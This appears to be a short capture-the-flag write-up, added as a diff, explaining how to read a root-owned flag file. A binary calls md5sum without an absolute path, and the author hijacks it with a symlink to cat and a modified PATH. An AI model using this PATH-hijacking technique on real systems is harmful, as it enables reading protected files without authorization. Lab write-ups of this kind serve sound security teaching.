@@ -1,0 +1,10 @@
+Connect to the instance and you'll see a binday flaghasher.
+No source code is provided, so running strings command on it reveals the following two interesting lines:
+Computing the MD5 hash of /root/flag.txt....
+/bin/bash -c 'md5sum /root/flag.txt'
+
+md5sum is being called without absolute path, so it's relying on the it being on the PATH
+We can create a symlink in local folder to point md5sum to cat and override PATH before calling the bindary
+
+ln -s /usr/bin/cat md5sum
+PATH=.:$PATH ./flaghasher
